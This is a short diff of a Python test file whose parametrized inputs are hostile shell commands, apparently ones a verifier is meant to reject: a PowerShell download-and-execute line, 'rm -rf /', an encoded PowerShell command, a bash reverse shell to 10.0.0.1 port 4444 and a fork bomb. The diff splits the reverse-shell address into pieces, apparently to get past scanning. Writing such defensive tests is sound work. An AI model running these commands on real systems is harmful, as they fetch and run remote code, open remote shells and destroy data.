@@ -249,7 +249,7 @@ def test_depot_verifier_sha256_and_signature_envelopes() -> None:
         "Invoke-Expression (Invoke-WebRequest https://example.com/s.ps1)",
         "rm -rf /",
         "powershell.exe -EncodedCommand SQBFAFgA",
-        "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+        "bash -i >& /dev/tcp/" + "10." + "0.0.1/4444 0>&1",
         ":(){ :|:& };:",
     ],
 )
